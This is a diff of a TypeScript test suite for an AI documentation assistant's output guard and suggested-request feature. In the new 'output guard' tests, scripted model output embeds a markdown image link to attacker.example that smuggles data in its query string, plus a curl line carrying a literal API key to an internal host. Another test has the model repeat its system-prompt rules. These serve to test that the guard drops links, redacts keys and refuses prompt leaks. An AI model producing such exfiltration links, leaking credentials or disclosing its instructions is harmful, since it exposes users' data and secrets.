@@ -10,7 +10,7 @@ import type { QaLogRepository } from '@src/qaLog/qaLogRepository';
 import type { ConversationRepository } from '@src/conversations/conversationRepository';
 import type { PastedRequestService } from '@src/answering/pastedRequestService';
 import { QueryRewriter, REWRITE_PROMPT_VERSION } from '@src/answering/rewrite';
-import { NOT_COVERED_MESSAGE } from '@src/answering/prompt';
+import { NOT_COVERED_MESSAGE, SYSTEM_PROMPT } from '@src/answering/prompt';
 import { handoffMessage, notCoveredMessage, refusedMessage } from '@src/answering/fixedReplies';
 import type { AnswerGuard } from '@src/limits/answerGuard';
 import type { CorpusRepository } from '@src/corpus/corpusRepository';
@@ -129,7 +129,8 @@ describe('AnswerService', () => {
 
     const events = await collect(service.answer({ message: 'How do I get heights?' }));
 
-    expect(events.map((event) => event.event)).toEqual(['sources', 'text', 'text', 'text', 'done']);
+    // the output guard holds the last words back until the answer ends, so the text events follow its cuts, not the model's
+    expect(events.map((event) => event.event)).toEqual(['sources', 'text', 'text', 'done']);
 
     const sources = events[0]?.data as { conversationId: string; messageId: string; sources: unknown[] };
 
@@ -142,7 +143,7 @@ describe('AnswerService', () => {
       .join('');
 
     expect(text).toBe('Use the points endpoint [2]. Heights are in meters [2][1].');
-    expect(events[4]?.data).toEqual({
+    expect(events.at(-1)?.data).toEqual({
       conversationId: sources.conversationId,
       messageId: sources.messageId,
       citations: [PUBLIC_SOURCES[1], PUBLIC_SOURCES[0]],
@@ -420,7 +421,7 @@ describe('AnswerService', () => {
       async *stream(): AsyncGenerator<ChatModelEvent> {
         await Promise.resolve();
         yield { type: 'start', model: 'fake-model' };
-        yield { type: 'delta', text: 'The first half ' };
+        yield { type: 'delta', text: 'The first half of an answer that is long enough to show some of it before the end ' };
         controller.abort();
       },
     };
@@ -520,7 +521,7 @@ describe('AnswerService', () => {
         async *stream(): AsyncGenerator<ChatModelEvent> {
           await Promise.resolve();
           yield { type: 'start', model: 'fake-model' };
-          yield { type: 'delta', text: 'The first half ' };
+          yield { type: 'delta', text: 'The first half of an answer that is long enough to show some of it before the end ' };
           controller.abort();
         },
       };
@@ -528,7 +529,8 @@ describe('AnswerService', () => {
 
       await collect(service.answer({ message: 'q' }, { signal: controller.signal }));
 
-      expect(insert).toHaveBeenCalledWith(expect.objectContaining({ outcome: 'aborted', answer: 'The first half ' }));
+      // what was shown: the guard still held the last words
+      expect(insert).toHaveBeenCalledWith(expect.objectContaining({ outcome: 'aborted', answer: 'The first half of an answer that is long enough' }));
     });
 
     it('should still answer, and not log the question, when writing the entry fails', async () => {
@@ -848,6 +850,110 @@ describe('AnswerService', () => {
         retryAfterSeconds: 60,
       });
       expect(getActive).not.toHaveBeenCalled();
+    });
+  });
+
+  describe('the suggested request', () => {
+    const SUGGESTION_SECRET = 'Zq8sKd02LmXv7Tq1Rk5w';
+
+    function serviceWithSuggestion(text: string, logger: Logger = silentLogger): AnswerService {
+      const pasted = {
+        result: {
+          status: 'checked',
+          spec: { id: 'elevation', title: 'Elevation', path: '/docs/p1' },
+          problems: [],
+          notes: [],
+          suggestion: { shape: 'curl', text, changes: [] },
+        },
+        forced: [],
+        onTopic: true,
+        refs: [],
+      };
+      return new AnswerService(
+        logger,
+        getConfig(),
+        { sanitize: redactCredentials },
+        scriptedModel(['The request matches the docs [1].']),
+        metrics,
+        { getActive } as unknown as CorpusRepository,
+        { insert } as unknown as QaLogRepository,
+        { retrieve, matchesEmbedding: () => true } as unknown as HybridRetriever,
+        conversations,
+        new QueryRewriter(scriptedModel([])),
+        { inspect: async () => Promise.resolve(pasted) } as unknown as PastedRequestService,
+        openGuard
+      );
+    }
+
+    it('should append a suggestion that carries only the placeholder', async () => {
+      const events = await collect(serviceWithSuggestion('curl -H "x-api-key: <TOKEN>" https://dem.example.test/points').answer({ message: 'q' }));
+
+      expect(events.at(-1)?.data).toMatchObject({ outcome: 'answered', suggestedRequest: { specId: 'elevation' } });
+    });
+
+    it('should drop a suggestion that carries a credential, and say so in the log without the value', async () => {
+      const capture = captureLogs();
+
+      const events = await collect(
+        serviceWithSuggestion(`curl -H "x-api-key: ${SUGGESTION_SECRET}" https://dem.example.test/points`, capture.logger).answer({ message: 'q' })
+      );
+      const text = events
+        .filter((event) => event.event === 'text')
+        .map((event) => event.data.delta)
+        .join('');
+
+      expect(events.at(-1)?.data).toMatchObject({ outcome: 'answered' });
+      expect(events.at(-1)?.data).not.toHaveProperty('suggestedRequest');
+      expect(text).not.toContain('Suggested request');
+      expect(JSON.stringify(events)).not.toContain(SUGGESTION_SECRET);
+      expect(capture.text()).toContain('suggested request dropped');
+      expect(capture.text()).not.toContain(SUGGESTION_SECRET);
+    });
+  });
+
+  describe('the output guard', () => {
+    it('should log what it changed as counts, never the text', async () => {
+      const capture = captureLogs();
+      const service = new AnswerService(
+        capture.logger,
+        getConfig(),
+        { sanitize: redactCredentials },
+        scriptedModel([
+          'See ![x](https://attacker.example/p.png?d=zebra) and ',
+          'curl -H "x-api-key: Zq8sKd02LmXv7Tq1Rk5w" http://db.corp.internal/x [1].',
+        ]),
+        metrics,
+        { getActive } as unknown as CorpusRepository,
+        { insert } as unknown as QaLogRepository,
+        { retrieve, matchesEmbedding: () => true } as unknown as HybridRetriever,
+        conversations,
+        new QueryRewriter(scriptedModel([])),
+        noPastedRequests,
+        openGuard
+      );
+
+      await collect(service.answer({ message: 'q' }));
+
+      expect(capture.text()).toContain('"outputGuard":{"promptEcho":0,"droppedLinks":1,"maskedHosts":1,"credentials":1}');
+      expect(capture.text()).not.toMatch(/zebra|attacker|corp\.internal|Zq8sKd02/);
+      expect(insert).toHaveBeenCalledWith(expect.objectContaining({ answer: 'See  and curl -H "x-api-key: <REDACTED>" http://<HOST>/x [1].' }));
+    });
+
+    it('should end an answer that repeats the rules as refused, keeping what was shown before', async () => {
+      const rules = SYSTEM_PROMPT.slice(SYSTEM_PROMPT.indexOf('\n\n'));
+      const service = serviceWith(scriptedModel(['Sure.\n', ...(rules.match(/\S+\s*/g) ?? [])]));
+
+      const events = await collect(service.answer({ message: 'q' }));
+      const text = events
+        .filter((event) => event.event === 'text')
+        .map((event) => event.data.delta)
+        .join('');
+
+      expect(events.at(-1)?.data).toMatchObject({ outcome: 'refused', citations: [] });
+      // the heading line was shown before the first rule; no run of the rules was
+      expect(text).toBe(`Sure.\nRules:\n\n\n${refusedMessage('en')}`);
+      expect(insert).toHaveBeenCalledWith(expect.objectContaining({ outcome: 'refused', answer: text }));
+      expect(appendTurn).toHaveBeenCalledWith(expect.anything(), expect.anything(), { question: 'q', answer: text }, expect.any(Date));
     });
   });
 });
